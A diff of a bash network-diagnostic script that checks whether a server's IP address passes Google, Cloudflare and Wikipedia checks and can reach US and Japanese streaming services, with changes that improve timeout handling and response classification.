        { [[ -s "$body_f" ]] && grep -qiE 'id="captcha-form"|class="g-recaptcha"|action="[^"]*/sorry/|unusual traffic from your computer|<title>[[:space:]]*Sorry\.\.\.' "$body_f" 2>/dev/null; }; then
         printf 'captcha|%s|google_sorry\n' "$reg"
         return 0
     fi
+    if [[ "$code" == "429" ]]; then
+        printf 'limited|%s|http_429\n' "$reg"
+        return 0
+    fi
 
-    if [[ "$loc_lc" =~ ^https?://([^/]+\.)?(google\.cn|g\.cn)(/|\?|$) ]] || \
+    if [[ "$loc_lc" =~ ^https?://([^/]+\.)?(google\.cn|g\.cn)(/|\?|$) || "$loc_lc" == *"pref=hkredirect"* ]] || \
        { [[ "$code" != "200" && -s "$body_f" ]] && grep -qiF 'www.google.cn' "$body_f" 2>/dev/null; }; then
         printf 'cn|CN|google_cn\n'
         return 0
@@ -10099,10 +14475,15 @@ classify_google_web_response() {
         return 0
     fi
 
-    if [[ "$code" == "200" && -s "$body_f" ]] && \
-       grep -qiE '<title>[^<]*Google|httpservice/retry/enablejs|name="q"|id="search"' "$body_f" 2>/dev/null; then
-        printf 'pass|%s|http_200\n' "$reg"
-        return 0
+    if [[ "$code" == "200" && -s "$body_f" ]]; then
+        if grep -qiE '<title>[[:space:]]*Sign in([[:space:]]*-[[:space:]]*Google Accounts)?[[:space:]]*</title>|accounts\.google\.com/ServiceLogin' "$body_f" 2>/dev/null; then
+            printf 'bad|%s|google_login\n' "$reg"
+            return 0
+        fi
+        if grep -qiE '<title>[^<]*Google|httpservice/retry/enablejs|name="q"|id="search"' "$body_f" 2>/dev/null; then
+            printf 'pass|%s|http_200\n' "$reg"
+            return 0
+        fi
     fi
 
     printf 'bad|%s|http_%s\n' "$reg" "${code:-000}"
@@ -10132,6 +14513,11 @@ probe_web_google_search() {
         -b "$g_cookies" \
         -w "%{http_code}" 2>/dev/null) || rc=$?
 
+    if ((rc == 28 || rc == 18)); then
+        rm -f "$hdr_f" "$body_f"
+        write_media_res "$out" "bad" "" "" "http_timeout"
+        return 0
+    fi
     local st="" reg="" det=""
     IFS='|' read -r st reg det <<<"$(classify_google_web_response "$code" "$hdr_f" "$body_f")"
 
@@ -10156,9 +14542,13 @@ probe_web_google_search() {
             -H "Sec-Fetch-User: ?1" \
             -b "$g_cookies" \
             -w "%{http_code}" 2>/dev/null) || rc=$?
-        local reg2=""
-        IFS='|' read -r st reg2 det <<<"$(classify_google_web_response "$code" "$hdr_f" "$body_f")"
-        [[ -n "$reg2" ]] && reg="$reg2"
+        if ((rc == 28 || rc == 18)); then
+            st="bad"; det="http_timeout"
+        else
+            local reg2=""
+            IFS='|' read -r st reg2 det <<<"$(classify_google_web_response "$code" "$hdr_f" "$body_f")"
+            [[ -n "$reg2" ]] && reg="$reg2"
+        fi
     fi
     rm -f "$hdr_f" "$body_f"
 
@@ -10224,18 +14614,24 @@ classify_cf_waf_response() {
 aggregate_cf_waf_quorum() {
     local cf_loc="$1" cf_colo="$2"
     shift 2
-    local n_pass=0 n_chal=0 n_blk=0 n_hit=0 item v c _
+    local n_total=$# n_pass=0 n_chal=0 n_blk=0 n_hit=0 item v c _
     for item in "$@"; do
         [[ -z "$item" ]] && continue
         IFS='|' read -r v c _ <<<"$item"
         [[ -z "$cf_colo" && -n "$c" ]] && cf_colo="$c"
         case "$v" in
-            pass)      ((n_pass++)) ;;
-            challenge) ((n_chal++)) ;;
-            block)     ((n_blk++)) ;;
+            pass)      ((++n_pass)) ;;
+            challenge) ((++n_chal)) ;;
+            block)     ((++n_blk)) ;;
         esac
     done
     n_hit=$((n_chal + n_blk))
+
+    # On 5-zone probes, a single responding zone with 4 transport errors lacks multi-site quorum
+    if ((n_total >= 4 && (n_pass + n_hit) < 2)); then
+        printf 'bad|||insufficient_quorum\n'
+        return 0
+    fi
 
     if ((n_hit >= 2)); then
         if ((n_blk > n_chal)); then
@@ -10305,7 +14701,11 @@ probe_web_cloudflare_edge() {
                 -H "Sec-Fetch-Site: none" \
                 -H "Sec-Fetch-User: ?1" \
                 -w "%{http_code}" 2>/dev/null) || t_rc=$?
-            printf '%s|%d\n' "$(classify_cf_waf_response "$t_code" "$h_f" "$b_f")" "$t_rc" >"$r_f"
+            if ((t_rc == 28 || t_rc == 18)); then
+                printf 'err||http_timeout|%d\n' "$t_rc" >"$r_f"
+            else
+                printf '%s|%d\n' "$(classify_cf_waf_response "$t_code" "$h_f" "$b_f")" "$t_rc" >"$r_f"
+            fi
             rm -f "$h_f" "$b_f"
         ) &
     done
@@ -10326,7 +14726,7 @@ probe_web_cloudflare_edge() {
             local v_part c_part d_part rc_part
             IFS='|' read -r v_part c_part d_part rc_part <"$r_f"
             verdicts+=("${v_part}|${c_part}|${d_part}")
-            [[ "$rc_part" =~ ^(6|7)$ ]] && ((unreach6_fails++))
+            [[ "$rc_part" =~ ^(6|7)$ ]] && ((++unreach6_fails))
             rm -f "$r_f"
         fi
     done
@@ -10342,25 +14742,35 @@ probe_web_cloudflare_edge() {
 
 probe_web_wikipedia_block() {
     local stack="$1" ip="$2" out="$3"
-    local resp=""
-    resp=$(curl_s "$stack" "https://en.wikipedia.org/w/api.php?action=query&list=blocks|globalblocks&bkip=${ip}&bgip=${ip}&bgprop=target|reason|range&format=json" \
-        -fsS --max-time 7 -A "$UA_PASTE" 2>/dev/null || true)
-    if [[ -z "$resp" ]] || ! jq -e '.query' >/dev/null 2>&1 <<<"$resp"; then
-        resp=$(curl_aux -fsS --max-time 7 -A "$UA_PASTE" \
-            "https://en.wikipedia.org/w/api.php?action=query&list=blocks|globalblocks&bkip=${ip}&bgip=${ip}&bgprop=target|reason|range&format=json" 2>/dev/null || true)
-    fi
-    if [[ -z "$resp" ]] || ! jq -e '.query' >/dev/null 2>&1 <<<"$resp"; then
+    local wiki_url="https://en.wikipedia.org/w/api.php?action=query&list=blocks%7Cglobalblocks&bkip=${ip}&bgip=${ip}&bgprop=target%7Creason%7Crange&format=json"
+    local resp="" rc=0
+    resp=$(curl_s "$stack" "$wiki_url" \
+        -fsS --max-time 7 -A "$UA_PASTE" 2>/dev/null) || rc=$?
+    if ((rc == 28 || rc == 18)); then
         write_media_res "$out" "bad" "" "" ""
         return 0
     fi
-    local blk_cnt=0 reason=""
+    if [[ -z "$resp" ]] || ! jq -e '(.query.blocks | type == "array") and (.query.globalblocks | type == "array") and (.query.blocks | all(type == "object")) and (.query.globalblocks | all(type == "object"))' >/dev/null 2>&1 <<<"$resp"; then
+        local rc_aux=0
+        resp=$(curl_q ${USE_NIC:+--interface "$USE_NIC"} -fsS --max-time 7 -A "$UA_PASTE" \
+            "$wiki_url" 2>/dev/null) || rc_aux=$?
+        ((rc_aux == 28 || rc_aux == 18)) && resp=""
+    fi
+    if [[ -z "$resp" ]] || ! jq -e '(.query.blocks | type == "array") and (.query.globalblocks | type == "array") and (.query.blocks | all(type == "object")) and (.query.globalblocks | all(type == "object"))' >/dev/null 2>&1 <<<"$resp"; then
+        [[ "$stack" == "6" && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" "" || write_media_res "$out" "bad" "" "" ""
+        return 0
+    fi
+    local blk_cnt="" reason=""
     IFS=$'\t' read -r blk_cnt reason < <(
         jq -r '[
-            ((.query.blocks // [] | length) + (.query.globalblocks // [] | length)),
+            ((.query.blocks | length) + (.query.globalblocks | length)),
             ((.query.globalblocks[0].reason // .query.blocks[0].reason // "") | gsub("[\r\n|\t]"; " "))
-        ] | @tsv' <<<"$resp" 2>/dev/null || echo "0"
+        ] | @tsv' <<<"$resp" 2>/dev/null || echo ""
     )
-    if [[ "$blk_cnt" =~ ^[0-9]+$ ]] && ((blk_cnt > 0)); then
+    if [[ ! "$blk_cnt" =~ ^[0-9]+$ ]]; then
+        write_media_res "$out" "bad" "" "" ""
+    elif ((blk_cnt > 0)); then
+        reason=$(mask_inline_ips "$reason")
         write_media_res "$out" "ro_edit" "" "" "${reason:0:64}"
     else
         write_media_res "$out" "pass" "" "" "unblocked"
@@ -10371,44 +14781,107 @@ probe_web_wikipedia_block() {
 # Stage 3: Smart Regional Streaming Unlock Probes (Repaired & Curated)
 # ==============================================================================
 
+reg_fetch() {
+    local stack="$1" url="$2"
+    shift 2
+    REG_CODE="000"
+    REG_URL=""
+    REG_BODY=""
+    REG_RC=0
+    local raw="" meta=""
+    raw=$(curl_s "$stack" "$url" -sS --max-time 8 -A "$UA_CHROME" "$@" \
+        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || REG_RC=$?
+    meta=$(printf '%s\n' "$raw" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        REG_CODE="${BASH_REMATCH[1]}"
+        REG_URL="${BASH_REMATCH[2]}"
+    fi
+    REG_BODY=$(printf '%s' "$raw" | sed '/^_META_:/d')
+}
+
+reg_guard_http() {
+    local stack="$1" out="$2" allow_3xx="${3:-0}"
+    if ((REG_RC == 28 || REG_RC == 18)); then
+        write_media_res "$out" "bad" "" ""
+        return 0
+    fi
+    if [[ -z "$REG_CODE" || "$REG_CODE" == "000" ]]; then
+        if [[ "$stack" == "6" && ( $REG_RC -eq 6 || $REG_RC -eq 7 ) ]]; then
+            write_media_res "$out" "noipv6" "" ""
+        else
+            write_media_res "$out" "bad" "" ""
+        fi
+        return 0
+    fi
+    if [[ "$REG_CODE" == "429" ]]; then
+        write_media_res "$out" "limited" "" ""
+        return 0
+    fi
+    if [[ "$REG_CODE" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "" ""
+        return 0
+    fi
+    if ((allow_3xx == 0)) && [[ "$REG_CODE" =~ ^30[0-9]$ ]]; then
+        write_media_res "$out" "bad" "" ""
+        return 0
+    fi
+    return 1
+}
+
+reg_url_on_domain() {
+    local dom_re="$1" u="${REG_URL,,}"
+    [[ -z "$u" ]] && return 0
+    [[ "$u" =~ ^https?://([^/?#]+\.)?(${dom_re})([/:?#]|$) ]]
+}
+
+reg_is_generic_html() {
+    local u="${REG_URL,,}" bl="${REG_BODY,,}"
+    [[ "$bl" == "<html>maintenance</html>" || "$bl" == *"website temporarily unavailable"* || "$bl" == *"service temporarily unavailable"* ]] && return 0
+    if [[ "$u" =~ /(login|signin)(/|\?|$) && "$u" != *"myvideo.net.tw/login"* && "$u" != *"id.hulu.jp"* ]]; then
+        return 0
+    fi
+    if [[ "$u" != *"myvideo.net.tw/login"* && "$u" != *"id.hulu.jp"* ]] && \
+       grep -qiE '<input[^>]*type[[:space:]]*=[[:space:]]*["'\'']?password["'\''[:space:]/>]' <<<"$REG_BODY"; then
+        return 0
+    fi
+    grep -qiE '<title>[^<]*(Maintenance|Service Unavailable|Temporarily Unavailable|Error Page|50[0-9] |404 )[^<]*</title>' <<<"$REG_BODY" && return 0
+    grep -qiE '(<title>|<title>[^<]*[^A-Za-z])(Sign[[:space:]-]*in|Log[[:space:]-]*in)(</title>|[^A-Za-z<][^<]*</title>)' <<<"$REG_BODY" && return 0
+    return 1
+}
+
 probe_reg_hbomax() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.max.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.max.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp code
-    resp=$(curl_s "$stack" "https://www.max.com/" -sLi --max-time 10 -A "$UA_CHROME" -w "\n_CODE_:%{http_code}|_URL_:%{url_effective}" 2>/dev/null || true)
-    code=$(printf '%s' "$resp" | sed -n 's/^_CODE_:\([0-9]*\)|.*/\1/p' | tail -n 1)
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    local reg
-    reg=$(printf '%s' "$resp" | grep -oE 'countryCode=[A-Z]{2}' | head -n 1 | cut -d= -f2 || true)
-    if [[ "$resp" == *"geo-availability"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 reg=""
+    reg_fetch "$stack" "https://www.max.com/" -Li --max-time 10
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "max\.com|hbomax\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    reg=$(printf '%s' "$REG_BODY" | grep -oE 'countryCode=[A-Z]{2}' | head -n 1 | cut -d= -f2 || true)
+    if [[ "$REG_URL" == *"geo-availability"* || "$REG_BODY" == *"geo-availability"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ -n "$reg" && "$code" == "200" ]]; then
+    elif [[ -n "$reg" && "$REG_CODE" == "200" ]]; then
         write_media_res "$out" "yes" "$reg" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_peacock() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.peacocktv.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.peacocktv.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local res code url
-    res=$(curl_s "$stack" "https://www.peacocktv.com/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"; url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"unavailable"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.peacocktv.com/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "peacocktv\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "${REG_URL,,}" == *"unavailable"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
+    elif [[ "$REG_CODE" == "200" && "${REG_BODY,,}" == *"peacock"* ]] && ! reg_is_generic_html; then
         write_media_res "$out" "yes" "US" ""
     else
         write_media_res "$out" "bad" "" ""
@@ -10417,22 +14890,18 @@ probe_reg_peacock() {
 
 probe_reg_paramount() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.paramountplus.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.paramountplus.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local res code url
-    res=$(curl_s "$stack" "https://www.paramountplus.com/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"; url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    local seg
-    seg=$(awk -F'/' '{print toupper($4)}' <<<"$url")
-    if [[ "$seg" == "INTL" || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 seg=""
+    reg_fetch "$stack" "https://www.paramountplus.com/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "paramountplus\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    seg=$(awk -F'/' '{print toupper($4)}' <<<"$REG_URL")
+    if [[ "$seg" == "INTL" || "${REG_URL,,}" == *"intl"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
+    elif [[ "$REG_CODE" == "200" && "${REG_BODY,,}" == *"paramount"* ]] && ! reg_is_generic_html; then
         [[ ${#seg} -ne 2 ]] && seg="US"
         write_media_res "$out" "yes" "$seg" ""
     else
@@ -10442,551 +14911,547 @@ probe_reg_paramount() {
 
 probe_reg_hulu_us() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.hulu.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.hulu.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp meta code="" url="" body rc=0
-    resp=$(curl_s "$stack" "https://www.hulu.com/welcome" -sSL --compressed --max-time 8 -A "$UA_CHROME" \
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.hulu.com/welcome" -L --compressed \
         -H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8" \
         -H "Accept-Language: en-US,en;q=0.9" \
         -H "Sec-CH-UA: $SEC_CH_UA" -H "Sec-CH-UA-Full-Version-List: $SEC_CH_UA_FULL_VERSION_LIST" \
         -H "Sec-CH-UA-Mobile: ?0" -H 'Sec-CH-UA-Platform: "Windows"' \
-        -H "Sec-Fetch-Dest: document" -H "Sec-Fetch-Mode: navigate" -H "Sec-Fetch-Site: none" \
-        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc=$?
-    meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r')
-    if [[ "$meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
-        code="${BASH_REMATCH[1]}"
-        url="${BASH_REMATCH[2]}"
-    fi
-    body=$(printf '%s' "$resp" | sed '/^_META_:/d')
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" && $rc -eq 6 ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"disneyplus.com"* || "$code" == "403" || "$code" == "451" || "$body" == *"Hulu is available only in the U.S."* || "$body" == *"Reference #"* ]]; then
+        -H "Sec-Fetch-Dest: document" -H "Sec-Fetch-Mode: navigate" -H "Sec-Fetch-Site: none"
+    reg_guard_http "$stack" "$out" && return
+    if [[ "${REG_URL,,}" == *"disneyplus.com"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" || "$REG_BODY" == *"Hulu is available only in the U.S."* || "$REG_BODY" == *"Reference #"* ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]] && [[ "$body" == *"hulustream"* || "$body" == *"Disney+"* || "$body" == *"Free Trial"* ]]; then
+    elif reg_url_on_domain "hulu\.com" && [[ "$REG_CODE" == "200" ]] && [[ "$REG_BODY" == *"hulustream"* || "$REG_BODY" == *"Disney+"* || "$REG_BODY" == *"Free Trial"* ]] && ! reg_is_generic_html; then
         write_media_res "$out" "yes" "US" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_fubo() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "api.fubo.tv")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "api.fubo.tv")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp
-    resp=$(curl_s "$stack" "https://api.fubo.tv/v3/location" -sS --max-time 8 -A "$UA_CHROME" \
-        -H "origin: https://www.fubo.tv" -H "referer: https://www.fubo.tv/" 2>/dev/null || true)
-    if [[ -z "$resp" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    local cc allowed
-    cc=$(jq -r '.country_code2 // empty' <<<"$resp" 2>/dev/null || true)
-    allowed=$(jq -r 'if .network_allowed == null then "" else (.network_allowed|tostring) end' <<<"$resp" 2>/dev/null || true)
-    if [[ "$resp" == *"NO_SERVICE_IN_COUNTRY"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 cc="" allowed=""
+    reg_fetch "$stack" "https://api.fubo.tv/v3/location" \
+        -H "origin: https://www.fubo.tv" -H "referer: https://www.fubo.tv/"
+    reg_guard_http "$stack" "$out" && return
+    if [[ "$REG_BODY" == *"NO_SERVICE_IN_COUNTRY"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
+    if [[ "$REG_CODE" != "200" ]] || ! jq -e 'type == "object" and has("country_code2")' <<<"$REG_BODY" >/dev/null 2>&1; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    cc=$(jq -r '.country_code2 // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    allowed=$(jq -r 'if .network_allowed == null then "" else (.network_allowed|tostring) end' <<<"$REG_BODY" 2>/dev/null || true)
     case "$cc" in
         US|CA|ES|FR)
             if [[ "$allowed" == "false" ]]; then
                 write_media_res "$out" "idc" "$cc" ""
-            else
+            elif [[ "$allowed" == "true" ]]; then
                 write_media_res "$out" "yes" "$cc" ""
+            else
+                write_media_res "$out" "bad" "" ""
             fi
             ;;
-        *)
+        [A-Z][A-Z])
             write_media_res "$out" "no" "" ""
+            ;;
+        *)
+            write_media_res "$out" "bad" "" ""
             ;;
     esac
 }
 
 probe_reg_tubi() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "tubitv.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "tubitv.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp meta code="" url="" body cc
-    resp=$(curl_s "$stack" "https://tubitv.com/" -sSL --compressed --max-time 8 -A "$UA_CHROME" \
-        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null || true)
-    meta=$(printf '%s\n' "$resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
-    if [[ "$meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
-        code="${BASH_REMATCH[1]}"
-        url="${BASH_REMATCH[2]}"
-    fi
-    body=$(printf '%s' "$resp" | sed '/^_META_:/d')
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"gdpr.tubi.tv"* || "$url" == *"unavailable"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 cc=""
+    reg_fetch "$stack" "https://tubitv.com/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    if [[ "${REG_URL,,}" == *"gdpr.tubi.tv"* || "${REG_URL,,}" == *"unavailable"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
-        cc=$(printf '%s' "$body" | grep -oE '"country":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
+        return
+    fi
+    reg_url_on_domain "tubitv\.com|tubi\.tv" || { write_media_res "$out" "bad" "" ""; return; }
+    cc=$(printf '%s' "$REG_BODY" | grep -oE '"country":"[A-Z]{2}"' | head -n 1 | cut -d'"' -f4 || true)
+    if [[ "$REG_CODE" == "200" ]] && [[ -n "$cc" || "${REG_BODY,,}" == *"tubitv"* ]] && ! reg_is_generic_html; then
         write_media_res "$out" "yes" "${cc:-US}" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_sling() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.sling.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.sling.com")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local res code url
-    res=$(curl_s "$stack" "https://www.sling.com/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"; url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$url" == *"geo-block"* || "$code" == "403" || "$code" == "451" ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://www.sling.com/" -L --compressed
+    reg_guard_http "$stack" "$out" && return
+    reg_url_on_domain "sling\.com" || { write_media_res "$out" "bad" "" ""; return; }
+    if [[ "${REG_URL,,}" == *"geo-block"* || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
+    elif [[ "$REG_CODE" == "200" && "${REG_BODY,,}" == *"sling"* ]] && ! reg_is_generic_html; then
         write_media_res "$out" "yes" "US" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 # JP Regional Checks
 probe_reg_abema() {
     local stack="$1" out="$2"
-    local resp
-    resp=$(curl_s "$stack" "https://api.abema.io/v1/ip/check?device=android" -sSL --max-time 8 -A "$UA_ANDROID" 2>/dev/null || true)
-    if [[ -z "$resp" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-        return
-    fi
-    if [[ "$resp" == *"anonymous_ip"* ]]; then
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 cc="" anon=""
+    reg_fetch "$stack" "https://api.abema.io/v1/ip/check?device=android" -L -A "$UA_ANDROID"
+    reg_guard_http "$stack" "$out" && return
+    anon=$(jq -r 'if .anonymous_ip == true then "true" elif ((.error // .message // "") | tostring | ascii_downcase | contains("anonymous_ip")) then "true" else "" end' <<<"$REG_BODY" 2>/dev/null || true)
+    if [[ "$anon" == "true" || "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
-    local cc
-    cc=$(jq -r '.isoCountryCode // empty' <<<"$resp" 2>/dev/null || true)
+    [[ "$REG_CODE" == "200" ]] || { write_media_res "$out" "bad" "" ""; return; }
+    cc=$(jq -r '.isoCountryCode // empty' <<<"$REG_BODY" 2>/dev/null || true)
     if [[ "$cc" == "JP" ]]; then
         write_media_res "$out" "yes" "JP" ""
-    elif [[ -n "$cc" ]]; then
+    elif [[ "$cc" =~ ^[A-Z]{2}$ ]]; then
         write_media_res "$out" "limited" "$cc" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_dmmtv() {
     local stack="$1" out="$2"
-    local resp
-    resp=$(curl_s "$stack" "https://api.beacon.dmm.com/v1/streaming/start" -sS --max-time 8 -A "$UA_CHROME" \
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0 blk="" bst=""
+    reg_fetch "$stack" "https://api.beacon.dmm.com/v1/streaming/start" \
         -X POST -H "Content-Type: application/json" \
-        -d '{"player_name":"dmmtv_browser","player_version":"0.0.0","content_type_detail":"VOD_SVOD","content_id":"11uvjcm4fw2wdu7drtd1epnvz","purchase_product_id":null}' 2>/dev/null || true)
-    if [[ -z "$resp" ]]; then
-        [[ "$stack" == "6" ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
-    elif [[ "$resp" == *"FOREIGN"* ]]; then
+        -d '{"player_name":"dmmtv_browser","player_version":"0.0.0","content_type_detail":"VOD_SVOD","content_id":"11uvjcm4fw2wdu7drtd1epnvz","purchase_product_id":null}'
+    reg_guard_http "$stack" "$out" && return
+    if [[ "$REG_CODE" == "403" || "$REG_CODE" == "451" ]]; then
         write_media_res "$out" "no" "" ""
-    elif [[ "$resp" == *"UNAUTHORIZED"* ]]; then
+        return
+    fi
+    if ! jq -e 'type == "object"' <<<"$REG_BODY" >/dev/null 2>&1; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    blk=$(jq -r 'if .is_blocked == null then "" else (.is_blocked|tostring) end' <<<"$REG_BODY" 2>/dev/null || true)
+    bst=$(jq -r '.block_status // empty' <<<"$REG_BODY" 2>/dev/null || true)
+    if [[ "$bst" == *"FOREIGN"* || "$REG_BODY" == *'"FOREIGN"'* ]]; then
+        write_media_res "$out" "no" "" ""
+    elif [[ "$REG_CODE" == "200" ]] && [[ "$blk" == "false" || "$bst" == "NONE" ]]; then
         write_media_res "$out" "yes" "JP" ""
     else
-        write_media_res "$out" "no" "" ""
+        write_media_res "$out" "bad" "" ""
     fi
 }
 
 probe_reg_hulujp() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "id.hulu.jp")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "id.hulu.jp")" ]]; then
         write_media_res "$out" "noipv6" "" ""
         return
     fi
-    local resp meta code="" url="" body
-    resp=$(curl_s "$stack" "https://id.hulu.jp/" -sSL --compressed --max-time 8 -A "$UA_CHROME" \
+    local REG_CODE="000" REG_URL="" REG_BODY="" REG_RC=0
+    reg_fetch "$stack" "https://id.hulu.jp/" -L --compressed \
         -H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8" \
         -H "Accept-Language: ja,en-US;q=0.9,en;q=0.8" \
         -H "Sec-CH-UA: $SEC_CH_UA" -H "Sec-CH-UA-Full-Version-List: $SEC_CH_UA_FULL_VERSION_LIST" \
